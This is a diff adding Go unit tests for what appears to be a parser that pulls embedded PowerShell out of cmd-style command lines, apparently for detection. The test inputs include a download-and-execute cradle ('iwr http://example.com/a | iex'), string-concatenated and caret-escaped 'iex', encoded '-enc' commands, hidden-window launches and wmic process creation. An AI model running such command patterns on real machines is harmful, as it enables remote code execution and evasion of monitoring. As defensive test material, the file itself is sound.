@@ -222,3 +222,50 @@ func TestOpenBudget(t *testing.T) {
 		t.Errorf("Open: %+v %v", r, ok)
 	}
 }
+
+// A line typed at a prompt or taken from a batch file is read as cmd does it
+// when it shows cmd's syntax.
+func TestOpenBatchLine(t *testing.T) {
+	b, c := enc("Get-Date"), enc("Get-Host")
+	checkOpen(t, []openCase{
+		{`powershell -c iwr http://example.com/a ^| iex`, "ps", list{`iwr http://example.com/a | iex`}, nil},
+		{`powershell -c "$a='Write-'+'Host hi'" ^; ie^x $a`, "ps", list{`$a='Write-'+'Host hi' ; iex $a`}, nil},
+		{`powershell -c "iex ('Write-'+'Host hi')" & exit`, "ps", list{`iex ('Write-'+'Host hi')`}, list{`exit`}},
+		{`powershell -c "iex ('Write-'+'Host hi')"&& exit`, "ps", list{`iex ('Write-'+'Host hi')`}, list{`exit`}},
+		{`powershell -enc ` + b + ` & powershell -enc ` + c, "ps", list{"-enc " + b, "-enc " + c}, nil},
+		{`powershell -c $x='Write-Host a' & powershell -c iex $x`, "ps", list{`$x='Write-Host a'`, `iex $x`}, nil},
+		{`ping -n 5 192.0.2.1 >nul & powershell -enc ` + b, "ps", list{"-enc " + b}, list{`ping -n 5 192.0.2.1 >nul`}},
+		{`wmic process call create "powershell -c Get-Date" & exit`, "wmic", list{`Get-Date`}, list{`exit`}},
+	})
+	// All of this is PowerShell's.
+	for _, code := range []string{
+		`& {Get-Date}`, `&{Get-Date}`, `$a=1; & {$a}`, `$a | & {$input}`, `(& {1})`, `$a=& {1}`, `{1} | % {& $_}`, `& 'C:\a b.exe' 1`,
+		`'a & b'`, `'a ^| b' -match '^(a)'`, `git show HEAD^`, `iwr http://example.com/?a=1&b=2`, `Get-Date 2>&1`, `Get-Date | Out-Host`,
+		`Get-Date; & cmd /c dir`, `'a' -replace '^a','b' & 'c'`,
+	} {
+		checkOpen(t, []openCase{{`powershell -c ` + code, "ps", list{code}, nil}})
+	}
+	checkOpen(t, []openCase{
+		{`powershell -c "gci & exit"`, "ps", list{`gci & exit`}, nil},
+		{`powershell -c "a \"b & exit\" c"`, "ps", list{`a "b & exit" c`}, nil},
+		{`powershell -c "gc a.txt" | iex`, "ps", list{`gc a.txt | iex`}, nil},
+	})
+}
+
+// The commands of cmd need no cmd /c in front.
+func TestOpenBareCommands(t *testing.T) {
+	b := enc("Get-Date")
+	checkOpen(t, []openCase{
+		{`start /b powershell -w hidden -c "Get-Date"`, "ps", list{`Get-Date`}, nil},
+		{`echo Get-Date | powershell -`, "stdin", list{`Get-Date`}, nil},
+		{`set x=Get-Date&& powershell iex $env:x`, "var", list{`Get-Date`}, nil},
+		{`@echo off & powershell -enc ` + b, "ps", list{"-enc " + b}, list{`echo off`}},
+		{`@powershell -c Get-Date`, "ps", list{`Get-Date`}, nil},
+		{`call cmd /c powershell -c Get-Date`, "cmd", list{`Get-Date`}, nil},
+		{`if exist a.txt powershell -c Get-Date`, "ps", list{`Get-Date`}, list{`if exist a.txt`}},
+	})
+	checkNot(t, `start powershell -ArgumentList '-enc `+b+`'`, `Start PowerShell and run Get-Date`, `echo powershell -c Get-Date`,
+		`set x=powershell -c Get-Date`, `set x 1; powershell -c Get-Date`, `if ($x) { powershell -c Get-Date }`, `for ($i=0;;) {powershell -c a}`,
+		`echo hello | powershell is a common pattern`, `@{a='powershell -c Get-Date'}`, `@('a') | powershell -c Get-Date`,
+		`Call powershell from cmd`, `echo 'a' > b; powershell -c Get-Date`)
+}
